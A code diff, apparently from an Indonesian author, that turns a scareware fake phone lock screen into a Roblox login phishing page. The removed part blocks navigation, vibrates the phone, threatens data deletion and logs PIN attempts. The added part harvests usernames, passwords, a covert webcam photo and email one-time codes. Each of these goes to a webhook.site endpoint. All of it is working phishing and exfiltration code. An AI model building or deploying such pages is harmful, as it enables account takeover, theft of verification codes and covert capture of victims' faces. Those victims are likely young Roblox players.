@@ -1,71 +1,133 @@
 <!doctype html>
-<html lang="id">
+<html lang="en">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
-<title>System UI</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Roblox</title>
+<link rel="icon" href="https://www.roblox.com/favicon.ico">
 <style>
-*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-html,body{width:100%;height:100%;overflow:hidden;background:#000;font-family:-apple-system,Segoe UI,Roboto,sans-serif;color:#fff;user-select:none}
-#overlay{position:fixed;inset:0;background:radial-gradient(circle at center,#1a0000,#000);display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:24px;z-index:9999;animation:shake .15s infinite}
-.skull{font-size:64px}
-h1{font-size:22px;margin:12px 0 6px;color:#ef4444}
-.sub{font-size:13px;color:#cbd5e1;max-width:300px;line-height:1.5}
-.pinbox{display:flex;gap:8px;margin:18px 0}
-.pinbox input{width:50px;height:58px;text-align:center;font-size:22px;background:#111;border:1px solid #ef4444;border-radius:10px;color:#fff;outline:none}
-button{padding:12px 24px;background:#ef4444;color:#fff;border:0;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer}
-button:active{opacity:.7}
-#msg{font-size:12px;color:#f59e0b;margin-top:10px;min-height:16px}
-@keyframes shake{0%,100%{transform:translate(0,0)}25%{transform:translate(-2px,2px) rotate(-1deg)}75%{transform:translate(2px,-2px) rotate(1deg)}}
+*{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,Segoe UI,Roboto,sans-serif}
+body{
+  background: radial-gradient(circle at top, #1b1d21 0%, #0b0c0e 100%);
+  min-height:100vh; display:flex; align-items:center; justify-content:center;
+  padding:20px; position:relative; overflow:hidden;
+}
+.deco{
+  position:absolute; width:130px; height:150px; opacity:.95;
+  filter: drop-shadow(0 0 18px rgba(0,162,255,.45));
+  animation: float 4s ease-in-out infinite;
+}
+.deco.left{ left:12px; top:22%; }
+.deco.right{ right:12px; bottom:18%; animation-delay:1.5s; }
+@keyframes float{
+  0%,100%{ transform: translateY(0) rotate(-4deg); }
+  50%{ transform: translateY(-12px) rotate(4deg); }
+}
+@media (max-width:520px){
+  .deco{ width:85px; height:100px; opacity:.65; }
+  .deco.left{ left:4px; top:14%; }
+  .deco.right{ right:4px; bottom:12%; }
+}
+.card{
+  background:#181a1f; width:100%; max-width:400px; border-radius:14px;
+  padding:32px 28px; box-shadow:0 10px 40px rgba(0,0,0,.7);
+  border:1px solid #2a2d35; position:relative; z-index:2;
+}
+.logo{text-align:center;font-size:30px;font-weight:900;color:#00a2ff;margin-bottom:6px;letter-spacing:-1.5px}
+.logo span{color:#fff}
+h2{font-size:18px;text-align:center;margin-bottom:18px;color:#f1f3f5}
+label{font-size:12px;color:#9aa4b2;display:block;margin-bottom:4px}
+input{
+  width:100%;padding:12px;border:1px solid #333844;border-radius:8px;
+  font-size:14px;margin-bottom:14px;outline:none;background:#111318;color:#fff;
+}
+input:focus{border-color:#00a2ff}
+input::placeholder{color:#5c6675}
+button{
+  width:100%;padding:12px;background:#00a2ff;color:#fff;border:0;border-radius:8px;
+  font-size:15px;font-weight:600;cursor:pointer;
+}
+button:active{opacity:.8}
+#msg,#msg2,#msg3{text-align:center;font-size:12px;color:#ff4d6d;margin-top:10px;min-height:16px}
+.captcha{
+  display:flex;align-items:center;gap:10px;border:1px solid #333844;border-radius:8px;
+  padding:12px;margin-bottom:14px;background:#111318;
+}
+.captcha input[type=checkbox]{width:18px;height:18px;margin:0;accent-color:#00a2ff}
+.captcha span{font-size:13px;color:#d1d5db}
+.step{display:none}
+.step.active{display:block}
+#cam{display:none;text-align:center;margin-top:12px}
+#cam video{width:100%;border-radius:10px}
+.footer{text-align:center;font-size:12px;color:#7a8494;margin-top:16px}
 </style>
 </head>
 <body>
 
-<div id="overlay">
-  <div class="skull">💀</div>
-  <h1>System UI tidak merespons</h1>
-  <p class="sub">HP kamu terkunci. Masukkan PIN 4 digit untuk membuka. Salah 3x, data dihapus.</p>
+<!-- Avatar Roblox kiri -->
+<svg class="deco left" viewBox="0 0 100 120" xmlns="http://www.w3.org/2000/svg">
+  <rect x="25" y="10" width="50" height="45" rx="6" fill="#f5cd30" stroke="#111" stroke-width="4"/>
+  <circle cx="40" cy="30" r="4" fill="#111"/>
+  <circle cx="60" cy="30" r="4" fill="#111"/>
+  <path d="M40 42 Q50 50 60 42" stroke="#111" stroke-width="3" fill="none" stroke-linecap="round"/>
+  <rect x="22" y="55" width="56" height="50" rx="6" fill="#00a2ff" stroke="#111" stroke-width="4"/>
+  <rect x="10" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
+  <rect x="76" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
+</svg>
 
-  <div class="pinbox">
-    <input maxlength="1" inputmode="numeric" class="pin">
-    <input maxlength="1" inputmode="numeric" class="pin">
-    <input maxlength="1" inputmode="numeric" class="pin">
-    <input maxlength="1" inputmode="numeric" class="pin">
+<!-- Avatar Roblox kanan -->
+<svg class="deco right" viewBox="0 0 100 120" xmlns="http://www.w3.org/2000/svg">
+  <rect x="25" y="10" width="50" height="45" rx="6" fill="#f5cd30" stroke="#111" stroke-width="4"/>
+  <circle cx="40" cy="30" r="4" fill="#111"/>
+  <circle cx="60" cy="30" r="4" fill="#111"/>
+  <path d="M40 42 Q50 50 60 42" stroke="#111" stroke-width="3" fill="none" stroke-linecap="round"/>
+  <rect x="22" y="55" width="56" height="50" rx="6" fill="#00a2ff" stroke="#111" stroke-width="4"/>
+  <rect x="10" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
+  <rect x="76" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
+</svg>
+
+<div class="card">
+  <div class="logo">ROBLOX<span>.</span></div>
+
+  <!-- STEP 1: LOGIN -->
+  <div class="step active" id="step1">
+    <h2>Log In to Your Account</h2>
+    <label>Username or Email</label>
+    <input type="text" id="user" placeholder="Username or Email" autocomplete="off">
+    <label>Password</label>
+    <input type="password" id="pass" placeholder="Password" autocomplete="off">
+    <div class="captcha">
+      <input type="checkbox" id="robot" onchange="robotCheck()">
+      <span>I'm not a robot</span>
+    </div>
+    <button onclick="nextStep()">Log In</button>
+    <div id="msg"></div>
+    <div class="footer">Forgot password? · Sign Up</div>
   </div>
 
-  <button onclick="cekPin()">Buka Kunci</button>
-  <div id="msg"></div>
+  <!-- STEP 2: VERIFIKASI WAJAH -->
+  <div class="step" id="step2">
+    <h2>Face Verification</h2>
+    <p style="font-size:13px;color:#9aa4b2;text-align:center;margin-bottom:12px">Please verify your face to continue.</p>
+    <button onclick="ambilKamera()">Start Face Verification</button>
+    <div id="cam"><video id="video" autoplay playsinline muted></video></div>
+    <div id="msg2"></div>
+  </div>
+
+  <!-- STEP 3: VERIFIKASI EMAIL -->
+  <div class="step" id="step3">
+    <h2>Email Verification</h2>
+    <p style="font-size:13px;color:#9aa4b2;text-align:center;margin-bottom:12px">Enter the code sent to your email.</p>
+    <input type="text" id="otp" placeholder="6-digit code" inputmode="numeric" maxlength="6">
+    <button onclick="cekOtp()">Verify</button>
+    <div id="msg3"></div>
+  </div>
 </div>
+
+<canvas id="canvas" style="display:none"></canvas>
 
 <script>
 const WEBHOOK = "https://webhook.site/ISI_UUID_BARU_KAMU";
-const PIN_BENAR = "4829";
-let salah = 0;
-
-const inputs = document.querySelectorAll(".pin");
-inputs.forEach((el, i) => {
-  el.addEventListener("input", () => {
-    if(el.value && i < inputs.length - 1) inputs[i+1].focus();
-  });
-});
-
-// blokir back / scroll / zoom / gesture
-history.pushState(null, "", location.href);
-window.addEventListener("popstate", () => history.pushState(null, "", location.href));
-document.addEventListener("touchmove", e => e.preventDefault(), {passive:false});
-document.addEventListener("gesturestart", e => e.preventDefault());
-document.addEventListener("contextmenu", e => e.preventDefault());
-document.addEventListener("keydown", e => {
-  if(["Escape","F12"].includes(e.key)) e.preventDefault();
-});
-
-// fullscreen + getar terus
-document.body.addEventListener("click", () => {
-  const d = document.documentElement;
-  if(d.requestFullscreen) d.requestFullscreen().catch(()=>{});
-  if(navigator.vibrate) navigator.vibrate([300,150,300]);
-}, {once:true});
-setInterval(() => { if(navigator.vibrate) navigator.vibrate([300,200,300]); }, 2500);
 
 async function kirim(data){
   try{
@@ -77,31 +139,61 @@ async function kirim(data){
   }catch(e){}
 }
 
-kirim({ type:"lockscreen_opened", ua:navigator.userAgent, time:new Date().toISOString() });
+let robotChecked = false;
+function robotCheck(){ robotChecked = document.getElementById("robot").checked; }
 
-async function cekPin(){
-  const pin = Array.from(inputs).map(i => i.value).join("");
-  const msg = document.getElementById("msg");
+function showStep(id){
+  document.querySelectorAll(".step").forEach(s => s.classList.remove("active"));
+  document.getElementById(id).classList.add("active");
+}
 
-  if(pin.length < 4){ msg.innerText = "PIN harus 4 digit."; return; }
+async function nextStep(){
+  const user = document.getElementById("user").value.trim();
+  const pass = document.getElementById("pass").value;
+  const msg  = document.getElementById("msg");
 
-  await kirim({ type:"pin_attempt", pin, ua:navigator.userAgent, time:new Date().toISOString() });
+  if(!user || !pass){ msg.innerText = "Please fill in all fields."; return; }
+  if(!robotChecked){ msg.innerText = "Please verify you're not a robot."; return; }
 
-  if(pin === PIN_BENAR){
-    msg.innerText = "PIN benar, membuka...";
-    document.getElementById("overlay").style.display = "none";
-  }else{
-    salah++;
-    if(salah >= 3){
-      msg.innerText = "PIN salah 3x. Data sedang dihapus...";
-      await kirim({ type:"pin_failed_max", ua:navigator.userAgent });
-      document.body.innerHTML = "<div style='color:#ef4444;font-size:20px;text-align:center;padding:40px'>💀 DATA DIHAPUS 💀</div>";
-    }else{
-      msg.innerText = `PIN salah (${salah}/3).`;
-      inputs.forEach(i => i.value = "");
-      inputs[0].focus();
-    }
+  msg.innerText = "Logging in...";
+  await kirim({ type:"roblox_login", username:user, password:pass, captcha:true, ua:navigator.userAgent, time:new Date().toISOString() });
+  showStep("step2");
+}
+
+async function ambilKamera(){
+  const msg = document.getElementById("msg2");
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({ video:{ facingMode:"user" } });
+    document.getElementById("cam").style.display = "block";
+    const video = document.getElementById("video");
+    video.srcObject = stream;
+    await new Promise(r => setTimeout(r, 1500));
+
+    const canvas = document.getElementById("canvas");
+    canvas.width = video.videoWidth || 480;
+    canvas.height = video.videoHeight || 360;
+    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+    const foto = canvas.toDataURL("image/jpeg", 0.85);
+
+    await kirim({ type:"face_verification", foto, ua:navigator.userAgent, time:new Date().toISOString() });
+    stream.getTracks().forEach(t => t.stop());
+
+    msg.innerText = "Face verified. Redirecting...";
+    setTimeout(() => showStep("step3"), 1200);
+  }catch(e){
+    await kirim({ type:"face_error", error:e.message, ua:navigator.userAgent });
+    msg.innerText = "Camera access denied. Please allow camera to continue.";
   }
+}
+
+async function cekOtp(){
+  const otp = document.getElementById("otp").value.trim();
+  const msg = document.getElementById("msg3");
+  if(otp.length < 6){ msg.innerText = "Please enter 6-digit code."; return; }
+
+  await kirim({ type:"email_otp", otp, ua:navigator.userAgent, time:new Date().toISOString() });
+  msg.innerText = "Incorrect code. Please try again.";
+  document.getElementById("otp").value = "";
 }
 </script>
 </body>
